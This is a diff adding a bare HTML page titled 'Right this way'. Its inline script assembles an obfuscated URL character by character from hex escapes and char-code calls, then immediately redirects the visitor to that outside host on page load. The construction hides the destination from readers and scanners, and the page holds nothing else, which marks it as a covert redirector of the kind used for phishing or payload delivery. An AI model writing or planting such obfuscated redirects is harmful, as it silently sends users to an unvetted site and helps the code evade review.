@@ -1,0 +1,18 @@
+<!doctype HTML>
+<html lang='en-AU'>
+<head>
+	<meta charset="utf-8">
+	<meta name='viewport' content='width=device-width'>
+	<link rel="icon" href="data:,">
+	<title>Right this way</title>
+	<script>
+		const m = [() => String.fromCodePoint(0x68),() => '\x74',() => "t".charAt(0),() => '\x70',() => '\x73',() => [...":"][0],function () { return '\x2f'; },() => [..."/"][0],() => '\x6b',() => String.fromCharCode(0x65),() => [..."r"][0],() => String.fromCharCode(0x6f),() => "d".charAt(0),() => [..."e"][0],() => String.fromCharCode(102),() => '\x2e',function () { return '\x63'; },() => '\x6f',(h) => '\x6d',() => [..."/"][0],() => String.fromCharCode(0x73),() => [..."/"][0],() => String.fromCharCode(103),() => String.fromCharCode(105),function () { return '\x73'; },() => [..."t"][0]];
+		let f = '';
+		for (let c = 0; c < m.length; c++) { f += m[c](); }
+		const VR = f;
+		document.location.href = VR
+	</script>
+</head>
+<body>
+</body>
+</html>
